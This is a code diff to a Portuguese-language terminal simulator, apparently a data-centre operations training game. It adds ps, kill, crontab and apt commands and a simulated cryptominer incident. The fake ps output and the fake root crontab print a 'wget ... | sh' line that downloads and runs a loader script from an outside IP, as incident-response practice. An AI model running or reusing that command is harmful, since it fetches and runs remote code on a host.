@@ -258,7 +258,7 @@
   // ---------------- Comandos ----------------
   const CMDS = ['help', 'hostname', 'uname', 'uptime', 'whoami', 'id', 'date', 'pwd', 'cd', 'ls', 'cat', 'lscpu', 'nproc', 'free', 'df', 'du', 'lsblk',
     'ip', 'ethtool', 'ping', 'traceroute', 'ssh', 'sensors', 'ipmitool', 'dmesg', 'journalctl', 'smartctl', 'storcli', 'storcli64', 'perccli', 'perccli64',
-    'virsh', 'ceph', 'pcs', 'crm_mon', 'systemctl', 'top', 'rm', 'reboot', 'shutdown', 'poweroff', 'exit', 'logout', 'clear', 'history', 'ifconfig', 'lspci', 'nvidia-smi', 'rocm-smi'];
+    'virsh', 'ceph', 'pcs', 'crm_mon', 'systemctl', 'top', 'ps', 'kill', 'pkill', 'killall', 'crontab', 'apt', 'rm', 'reboot', 'shutdown', 'poweroff', 'exit', 'logout', 'clear', 'history', 'ifconfig', 'lspci', 'nvidia-smi', 'rocm-smi'];
 
   function help(env) {
     env.hl('Servidor Ubuntu 24.04 LTS com KVM/libvirt. Comandos úteis:');
@@ -273,6 +273,7 @@
       '  Cluster     pcs status · pcs node standby|unstandby <host> · ceph -s · ceph health detail · ceph osd tree · ceph df',
       '  Hardware    ipmitool sdr · ipmitool sel list · ipmitool chassis status',
       '  GPUs        nvidia-smi · nvidia-smi -L · nvidia-smi -r -i <gpu> · rocm-smi (AMD) · lspci',
+      '  Segurança   apt update · apt list --upgradable · apt upgrade · cat /var/run/reboot-required · ps aux · kill -9 <pid> · crontab -l | -r',
       '  Sessão      ssh <host> · reboot · exit',
       'Pipes: | grep [-i|-v] · | head -n N · | tail -n N · | wc -l',
     ]);
@@ -313,6 +314,10 @@
     const { state, dev, m, c, sp, host } = sh(env);
     const f = argv[1];
     if (!f) return;
+    if (f === '/var/run/reboot-required') {
+      const pend = DCT.sim.security.ensure(state).advisories.some((a) => a.pending.includes(dev.id));
+      return pend ? env.out('*** System restart required ***') : env.err('cat: /var/run/reboot-required: No such file or directory');
+    }
     if (f === '/etc/os-release') {
       return env.lines(['PRETTY_NAME="' + DISTRO + '"', 'NAME="Ubuntu"', 'VERSION_ID="24.04"', 'VERSION="24.04.1 LTS (Noble Numbat)"', 'VERSION_CODENAME=noble', 'ID=ubuntu', 'ID_LIKE=debian', 'HOME_URL="https://www.ubuntu.com/"', 'UBUNTU_CODENAME=noble']);
     }
@@ -938,6 +943,8 @@
       '',
       '    PID USER      PR  NI    VIRT    RES    SHR S  %CPU  %MEM     TIME+ COMMAND',
     ]);
+    const mn = miner(state, dev);
+    if (mn) env.out(lpad(mn.pid, 7) + ' root      20   0 2418332 1.9g    2216 R ' + lpad((sp.vcpu * 38).toFixed(1), 5) + '   0.8 ' + lpad(Math.max(1, state.time.hour - mn.openedAt) * 37 + ':12.06', 9) + ' kdevtmpfsi', 'err');
     run.forEach((x) => {
       const st = vms().state(state, x);
       const cpu = st === 'running' ? x.req.vcpu * 55 * (1 + (hash(x.id + state.time.hour) % 40) / 100) : st === 'crashed' ? x.req.vcpu * 100 : 0;
@@ -946,6 +953,93 @@
     env.out('   1873 root      20   0 1784312  41236  25600 S   0.7   0.0   4:12.58 libvirtd');
     env.out('    612 root      19  -1  ' + (u0(state, dev)) + '  28400 S   0.3   0.0   1:02.11 systemd-journal');
     void sp;
+  }
+  /** Minerador rodando neste host (incidente aberto e processo vivo). */
+  function miner(state, dev) {
+    const i = state.incidents.find((x) => x.kind === 'host_compromise' && x.targetId === dev.id && x.status === 'open');
+    return i && i.killed == null ? i : null;
+  }
+  function cmdPs(env) {
+    const { state, dev, sp } = sh(env);
+    const mn = miner(state, dev);
+    env.out('USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND');
+    env.out('root           1  0.0  0.0 167744 13092 ?        Ss   ' + 'ago01   0:41 /sbin/init');
+    env.out('root         612  0.0  0.0  80412 28400 ?        S<s  ago01   1:02 /usr/lib/systemd/systemd-journald');
+    env.out('root        1104  0.0  0.0  12020  7936 ?        Ss   ago01   0:00 sshd: /usr/sbin/sshd -D [listener] 0 of 10-100 startups');
+    env.out('root        1873  0.7  0.0 1784312 41236 ?       Ssl  ago01   4:12 /usr/sbin/libvirtd --timeout 120');
+    for (const c of vms().ofHost(state, dev.id)) env.out('libvirt+ ' + lpad(2200 + hash(c.id) % 900, 7) + ' ' + lpad((c.req.vcpu * 50 / sp.vcpu).toFixed(1), 4) + '  1.2 ' + lpad(Math.round(c.req.ramGB * 1.06 * 1048576), 7) + ' ' + lpad(c.req.ramGB * 1048576, 7) + ' ?        Sl   ago01  ' + lpad(Math.floor(state.time.hour % 1000) + ':' + z2(hash(c.id) % 60), 6) + ' /usr/bin/qemu-system-x86_64 -name guest=' + vms().name(state, c));
+    if (mn) {
+      env.out('root     ' + lpad(mn.pid, 7) + ' ' + lpad((sp.vcpu * 38).toFixed(0), 4) + '  0.8 2418332 1992216 ?       Ssl  ' + 'hoje  ' + lpad(Math.max(1, state.time.hour - mn.openedAt) * 37, 4) + ':12 /tmp/.X11-unix/kdevtmpfsi', 'err');
+      env.out('root     ' + lpad(mn.pid - 37, 7) + '  0.0  0.0   4612  1536 ?        S    hoje     0:00 /bin/sh -c wget -q -O - http://198.51.100.77/ldr.sh | sh', 'warn');
+    }
+  }
+  function cmdKill(env, argv) {
+    const { state, dev } = env;
+    const mn = state.incidents.find((x) => x.kind === 'host_compromise' && x.targetId === dev.id && x.status === 'open');
+    const cmd = argv[0];
+    const targets = argv.slice(1).filter((a) => !a.startsWith('-'));
+    if (!targets.length) return env.err(cmd === 'kill' ? 'kill: usage: kill [-s sigspec | -n signum | -sigspec] pid | jobspec ... or kill -l [sigspec]' : cmd + ': no process name specified');
+    for (const t of targets) {
+      const hit = mn && mn.killed == null && (cmd === 'kill' ? +t === mn.pid : /kdevtmpfsi/.test(t));
+      if (hit) { DCT.sim.security.killMiner(state, dev.id); continue; }
+      if (cmd === 'kill' && /^\d+$/.test(t)) { if (+t === 1 || +t === 1873 || +t === 612) return env.err('(recusado pelo NOC: processo essencial do host)'); return env.err('bash: kill: (' + t + ') - No such process'); }
+      if (cmd !== 'kill') return env.err(cmd + ': ' + t + ': no process found');
+      return env.err('bash: kill: ' + t + ': arguments must be process or job IDs');
+    }
+  }
+  function cmdCrontab(env, argv) {
+    const { state, dev } = env;
+    const mn = state.incidents.find((x) => x.kind === 'host_compromise' && x.targetId === dev.id && x.status === 'open');
+    if (argv.includes('-l')) {
+      if (mn && !mn.cron) return env.out('* * * * * wget -q -O - http://198.51.100.77/ldr.sh | sh > /dev/null 2>&1', 'err');
+      return env.out('no crontab for root');
+    }
+    if (argv.includes('-r')) {
+      if (mn && !mn.cron) { DCT.sim.security.removeCron(state, dev.id); return; }
+      return env.out('no crontab for root');
+    }
+    if (argv.includes('-e')) return env.dim('(editor não disponível no simulador: use crontab -l para ver e crontab -r para apagar)');
+    return env.err('crontab: usage error: file name must be specified for replace');
+  }
+  /** apt: boletins de segurança do DCT.sim.security viram pacotes a atualizar. */
+  function cmdApt(env, argv) {
+    const { state, dev } = env;
+    const SEC = DCT.sim.security;
+    const SD = DCT.data.security;
+    const sub = argv.slice(1).find((a) => !a.startsWith('-'));
+    const pend = SEC.ensure(state).advisories.filter((a) => SEC.hostStatus(state, a, dev.id) === 'vulnerable');
+    const pkgs = [...new Set(pend.map((a) => SD.advisories[a.kind].pkg))];
+    const ver = (pkg) => ({ 'openssh-server': '1:9.6p1-3ubuntu13.' + (5 + hash(pkg) % 4), 'linux-image-generic': '6.8.0.' + (49 + hash(pkg) % 9) + '.' + (49 + hash(pkg) % 9), 'libvirt-daemon-system': '10.0.0-2ubuntu8.' + (4 + hash(pkg) % 3) })[pkg] || '1.0';
+    if (sub === 'update') {
+      env.lines(['Hit:1 http://br.archive.ubuntu.com/ubuntu noble InRelease', 'Get:2 http://security.ubuntu.com/ubuntu noble-security InRelease [126 kB]', 'Get:3 http://br.archive.ubuntu.com/ubuntu noble-updates InRelease [126 kB]', 'Fetched 252 kB in 1s (310 kB/s)', 'Reading package lists... Done', 'Building dependency tree... Done', 'Reading state information... Done']);
+      return env.out(pkgs.length ? pkgs.length + ' package' + (pkgs.length > 1 ? 's' : '') + ' can be upgraded. Run \'apt list --upgradable\' to see ' + (pkgs.length > 1 ? 'them' : 'it') + '.' : 'All packages are up to date.', pkgs.length ? 'warn' : 'ok');
+    }
+    if (sub === 'list') {
+      env.out('Listing... Done');
+      for (const p of pkgs) env.out(p + '/noble-updates,noble-security ' + ver(p) + ' amd64 [upgradable from: ' + ver(p).replace(/\.(\d+)$/, (m, n) => '.' + (n - 2)) + ']', 'warn');
+      return;
+    }
+    const only = sub === 'install' ? argv.slice(2).find((a) => !a.startsWith('-')) : null;
+    if (sub === 'upgrade' || sub === 'full-upgrade' || sub === 'dist-upgrade' || (sub === 'install' && only)) {
+      if (sub === 'install' && !argv.includes('--only-upgrade') && !pkgs.includes(only)) return env.out(only + ' is already the newest version.');
+      const done = SEC.aptUpgrade(state, dev.id, only);
+      env.lines(['Reading package lists... Done', 'Building dependency tree... Done', 'Reading state information... Done', 'Calculating upgrade... Done']);
+      if (!done.length) return env.out('0 upgraded, 0 newly installed, 0 to remove and 0 not upgraded.');
+      env.out(done.length + ' upgraded, 0 newly installed, 0 to remove and 0 not upgraded.');
+      for (const d of done) { env.out('Unpacking ' + d.pkg + ' (' + ver(d.pkg) + ') ...'); env.out('Setting up ' + d.pkg + ' (' + ver(d.pkg) + ') ...'); }
+      if (done.some((d) => d.pkg === 'openssh-server')) env.out('Restarting ssh.service: sshd reiniciado (sua sessão continua).', 'dim');
+      if (done.some((d) => d.pkg === 'libvirt-daemon-system')) env.out('Restarting libvirtd.service: as VMs em execução não param.', 'dim');
+      if (done.some((d) => d.reboot)) {
+        env.out('');
+        env.out('Pending kernel upgrade!', 'warn');
+        env.out('Running kernel version:', 'warn');
+        env.out('  ' + KERNEL, 'warn');
+        env.out('The currently running kernel version is not the expected kernel version ' + ver('linux-image-generic').split('.').slice(0, 4).join('.').replace(/^6\.8\.0\./, '6.8.0-') + '-generic.', 'warn');
+        env.out('Reinicie o host para carregar o kernel novo (as VMs param ~1 h; migre-as antes se puder).', 'dim');
+      }
+      return;
+    }
+    return env.err('apt: use apt update · apt list --upgradable · apt upgrade · apt install --only-upgrade <pacote>');
   }
   const u0 = (state, dev) => lpad(Math.round(80000 + diskUsage(state, dev).journal * 10), 6) + '  ' + lpad(40000, 5);
 
@@ -1115,7 +1209,10 @@
           return;
         }
         case 'sudo': return T.shells.linux.exec(env, argv.slice(1));
-        case 'apt': case 'apt-get': return env.dim('(sem acesso a repositórios a partir do terminal simulado)');
+        case 'apt': case 'apt-get': return cmdApt(env, argv);
+        case 'ps': return cmdPs(env);
+        case 'kill': case 'pkill': case 'killall': return cmdKill(env, argv);
+        case 'crontab': return cmdCrontab(env, argv);
         default:
           return env.err(cmd + ': command not found');
       }
@@ -1147,6 +1244,8 @@
       if (c0 === 'smartctl') return ['-a', '--scan', '-d', 'megaraid,0', 'megaraid,1', 'megaraid,2', 'megaraid,3', '/dev/sda'];
       if (c0 === 'ipmitool') return ['sdr', 'sel', 'list', 'chassis', 'status', 'lan', 'print'];
       if (c0 === 'cat' || c0 === 'du' || c0 === 'ls' || c0 === 'rm') return ['/etc/os-release', '/var/log/', '/var/log/journal/', '/var/log/*', '/var/lib/libvirt/images/', '/proc/meminfo', '/proc/cpuinfo'];
+      if (c0 === 'apt') return ['update', 'list', '--upgradable', 'upgrade', 'install', '--only-upgrade', 'openssh-server', 'linux-image-generic', 'libvirt-daemon-system'];
+      if (c0 === 'crontab') return ['-l', '-r'];
       if (c0 === 'systemctl') return parts.length === 2 ? ['status', 'restart'] : ['libvirtd', 'ssh', 'systemd-journald'];
       return [];
     },
